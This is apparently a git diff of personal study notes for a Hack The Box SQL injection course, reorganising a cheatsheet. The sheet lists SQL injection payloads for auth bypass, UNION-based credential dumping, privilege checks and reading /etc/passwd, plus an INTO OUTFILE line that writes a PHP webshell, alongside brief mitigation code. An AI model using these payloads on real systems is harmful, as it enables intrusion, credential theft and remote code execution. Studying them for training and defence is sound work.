@@ -31,8 +31,9 @@ Core manual SQL injection module, built bottom-up: database/DBMS theory (relatio
 ## Tools & Commands
 Official module cheatsheet plus commands demonstrated across all sections:
 
-```
 ### MySQL basics (manual interaction, for understanding/testing queries directly)
+
+```
 mysql -u root -h docker.hackthebox.eu -P 3306 -p
 SHOW DATABASES
 USE users
@@ -56,70 +57,106 @@ SELECT * FROM logins LIMIT 2
 SELECT * FROM logins LIMIT 1, 2                            # offset 1, then return 2 rows
 SELECT * FROM table_name WHERE <condition>
 SELECT * FROM logins WHERE username LIKE 'admin%'          # % = zero-or-more wildcard, _ = exactly one char
+```
 
 ### MySQL operator precedence (highest to lowest)
+
+```
 # 1. Division (/), Multiplication (*), Modulus (%)
 # 2. Addition (+), Subtraction (-)
 # 3. Comparison (=, !=, <, >, <=, >=, LIKE)
 # 4. NOT (!)
 # 5. AND (&&)
 # 6. OR (||)
+```
 
 ### SQLi discovery payloads (and URL-encoded forms)
+
+```
 '   -> %27
 "   -> %22
 #   -> %23
 ;   -> %3B
 )   -> %29
+```
 
 ### Comments (to neutralize the rest of the original query)
+
+```
 -- -        # -- needs a trailing space; written with an extra dash to show it, or URL-encoded as --+
 #           # URL-encode as %23 since browsers treat raw # as a URL fragment
+```
 
 ### Auth Bypass
+
+```
 admin' or '1'='1
 ' or '1'='1
 admin'-- -
 admin')-- -                                                 # when the real query wraps conditions in parentheses
+```
 
 ### UNION clause basics
+
+```
 SELECT * FROM ports UNION SELECT * FROM ships               # combine results from two SELECTs; requires equal column count + compatible types
+```
 
 ### UNION Injection -- column count discovery
+
+```
 ' order by 1-- -                                            # increment until it errors; last success = column count
 cn' UNION select 1,2,3-- -                                   # trial UNION with placeholder column count; increment until it succeeds
+```
 
 ### UNION Injection -- confirm injection + find reflected column
+
+```
 cn' UNION select 1,@@version,3,4-- -                         # place a real function in place of a junk number to confirm + locate reflected column
 UNION select username, 2, 3, 4 from passwords-- -            # extract real data into a reflected column
+```
 
 ### DB Enumeration (fingerprinting)
+
+```
 SELECT @@version                                            # fingerprint MySQL (query output visible) -- e.g. 10.3.22-MariaDB-1ubuntu1
 SELECT POW(1,1)                                              # fingerprint MySQL (numeric-only output contexts)
 SELECT SLEEP(5)                                              # fingerprint MySQL (blind, no output -- time-based)
+```
 
 ### DB Enumeration (via INFORMATION_SCHEMA)
+
+```
 cn' UNION select 1,database(),2,3-- -                                                                      # current database name
 cn' UNION select 1,schema_name,3,4 from INFORMATION_SCHEMA.SCHEMATA-- -                                      # list all databases
 cn' UNION select 1,TABLE_NAME,TABLE_SCHEMA,4 from INFORMATION_SCHEMA.TABLES where table_schema='dev'-- -      # list tables in a database
 cn' UNION select 1,COLUMN_NAME,TABLE_NAME,TABLE_SCHEMA from INFORMATION_SCHEMA.COLUMNS where table_name='credentials'-- -   # list columns in a table
 cn' UNION select 1, username, password, 4 from dev.credentials-- -                                           # dump data from a table in ANOTHER database (dot operator)
+```
 
 ### Privileges
+
+```
 cn' UNION SELECT 1, user(), 3, 4-- -                                                                          # find current DB user
 cn' UNION SELECT 1, super_priv, 3, 4 FROM mysql.user WHERE user="root"-- -                                    # check for admin/superuser privileges
 cn' UNION SELECT 1, grantee, privilege_type, is_grantable FROM information_schema.user_privileges WHERE grantee="'root'@'localhost'"-- -   # list all user privileges
 cn' UNION SELECT 1, variable_name, variable_value, 4 FROM information_schema.global_variables where variable_name="secure_file_priv"-- -    # check secure_file_priv before attempting file I/O
+```
 
 ### File Injection (requires FILE privilege + secure_file_priv allowing it)
+
+```
 cn' UNION SELECT 1, LOAD_FILE("/etc/passwd"), 3, 4-- -                                                        # read a local file
 cn' UNION SELECT 1, LOAD_FILE("/var/www/html/search.php"), 3, 4-- -                                           # leak PHP source (view with Ctrl+U / view-source, browser renders HTML otherwise)
 SELECT * from users INTO OUTFILE '/tmp/credentials'                                                           # export query results to a file
 select 'file written successfully!' into outfile '/var/www/html/proof.txt'                                     # write a string to a local file (webroot test)
 cn' union select "",'<?php system($_REQUEST[0]); ?>', "", "" into outfile '/var/www/html/shell.php'-- -        # write a webshell into the web root -> RCE
 # trigger: http://SERVER_IP:PORT/shell.php?0=id
+```
 
 ### Mitigation (defender-side code patterns)
+
+```
 mysqli_real_escape_string($conn, $_POST['username'])                      # escape quotes before use in a query
 pg_escape_string(...)                                                       # PostgreSQL equivalent
 preg_match("/^[A-Za-z\s]+$/", $input)                                       # input validation -- reject anything not matching an expected pattern
